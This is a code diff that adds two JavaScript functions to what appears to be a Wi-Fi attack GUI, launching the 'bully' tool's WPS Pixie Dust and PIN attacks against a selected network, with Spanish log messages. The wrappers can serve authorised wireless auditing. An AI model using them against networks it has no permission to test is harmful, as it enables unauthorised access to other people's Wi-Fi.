@@ -6532,6 +6532,44 @@ window.mxReaverPin = async function () {
   }
 };
 
+window.mxBullyPixie = async function () {
+  const t = mxTarget();
+  if (!t.bssid) { log('Selecciona una red objetivo en Escanear.', 'warn'); return; }
+  const atkId = 'mx_bully_pixie';
+  if (!claimAttack(atkId)) return false;
+  log(`[WPS] Bully Pixie Linux contra ${t.ssid || t.bssid} CH${t.channel || '?'}.`, 'warn');
+  showProgress(true); setAttackRunning(true, 'Bully Pixie (Linux).');
+  try {
+    const r = await window.__invoke('linux_bully', { bssid: t.bssid, channel: t.channel || 0, pin: null, pixie: true, seconds: 120 });
+    return await handleWpsToolResult(r, t, 'bully-pixie');
+  } catch (e) { log('[WPS] ' + e, 'error'); return false; }
+  finally {
+    if (currentAttackId === atkId) currentAttackId = null;
+    showProgress(false);
+    setAttackRunning(false);
+  }
+};
+
+window.mxBullyPin = async function () {
+  const t = mxTarget();
+  const pin = valOrEmpty($('mx-pin')?.value);
+  if (!t.bssid) { log('Selecciona una red objetivo en Escanear.', 'warn'); return; }
+  if (!pin) { log('Indica el PIN WPS.', 'warn'); return; }
+  const atkId = 'mx_bully_pin';
+  if (!claimAttack(atkId)) return false;
+  log(`[WPS] Bully PIN Linux contra ${t.ssid || t.bssid} CH${t.channel || '?'}.`, 'warn');
+  showProgress(true); setAttackRunning(true, 'Bully PIN (Linux).');
+  try {
+    const r = await window.__invoke('linux_bully', { bssid: t.bssid, channel: t.channel || 0, pin, pixie: false, seconds: 120 });
+    return await handleWpsToolResult(r, t, 'bully-pin');
+  } catch (e) { log('[WPS] ' + e, 'error'); return false; }
+  finally {
+    if (currentAttackId === atkId) currentAttackId = null;
+    showProgress(false);
+    setAttackRunning(false);
+  }
+};
+
 window.mxInjectionTest = async function () {
   return window.linuxAirplay({ mode: 'injection_test' });
 };
